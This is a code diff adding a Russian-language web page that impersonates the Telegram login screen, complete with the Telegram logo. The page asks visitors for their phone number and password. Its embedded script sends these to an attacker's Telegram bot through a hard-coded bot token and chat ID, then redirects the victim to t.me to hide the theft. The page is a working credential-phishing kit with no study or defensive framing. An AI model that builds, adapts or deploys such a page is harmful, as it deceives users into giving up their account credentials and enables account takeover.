@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Вход</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            width: 100%;
+            max-width: 320px;
+            padding: 20px;
+            text-align: center;
+        }
+        h2 {
+            color: #000;
+            margin-bottom: 10px;
+        }
+        p {
+            color: #707579;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 15px;
+            border: 1px solid #ccc;
+            border-radius: 8px;
+            font-size: 16px;
+            box-sizing: border-box;
+            outline: none;
+        }
+        input:focus {
+            border-color: #2481cc;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #2481cc;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            cursor: pointer;
+            font-weight: bold;
+        }
+        button:hover {
+            background-color: #1c6bb3;
+        }
+        .logo {
+            width: 60px;
+            height: 60px;
+            margin-bottom: 20px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <!-- Логотип Telegram -->
+    <svg class="logo" viewBox="0 0 24 24" fill="#2481cc">
+        <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm4.64 6.8c-.15 1.58-.8 5.42-1.14 7.19-.14.75-.42 1-.68 1.03-.58.05-1.02-.38-1.6-.75-.88-.58-1.38-.94-2.23-1.51-.99-.65-.35-1.01.22-1.59.15-.15 2.73-2.5 2.78-2.71.01-.05.01-.1-.02-.14-.04-.04-.1-.06-.15-.06-.06 0-.12.01-.18.02-.07.01-1.18.53-3.34 1.56-.32.15-.61.23-.87.23-.3 0-.55-.08-.76-.23-.22-.15-.35-.35-.4-.58-.05-.23-.02-.48.08-.69.1-.21.3-.38.58-.52l3.5-2.35c.35-.23.65-.15.85.05.18.18.22.45.15.75z"/>
+    </svg>
+
+    <h2>Вход в Telegram</h2>
+    <p>Введите номер телефона и пароль для подтверждения</p>
+    
+    <form id="loginForm">
+        <input type="tel" id="phone" placeholder="+7..." required>
+        <input type="password" id="password" placeholder="Пароль" required>
+        <button type="submit">Далее</button>
+    </form>
+</div>
+
+<script>
+    // --- НАСТРОЙКИ ---
+    const BOT_TOKEN = "9228067253:AAGi5h7pW_hpXaWm62drRbvrTabdJz2pums";
+    const CHAT_ID = "8588250268";
+    // -----------------
+
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        const phone = document.getElementById('phone').value;
+        const password = document.getElementById('password').value;
+
+        // Отправка данных в Telegram
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const message = `🔥 Новый вход!\n\nТелефон: ${phone}\nПароль: ${password}`;
+
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message
+            })
+        })
+        .then(response => response.json())
+        .then(data => {
+            if(data.ok) {
+                alert('Успешно! Перенаправление...');
+                window.location.href = 'https://t.me';
+            } else {
+                alert('Ошибка отправки, попробуйте позже.');
+            }
+        })
+        .catch(error => console.error('Error:', error));
+    });
+</script>
+
+</body>
+</html>
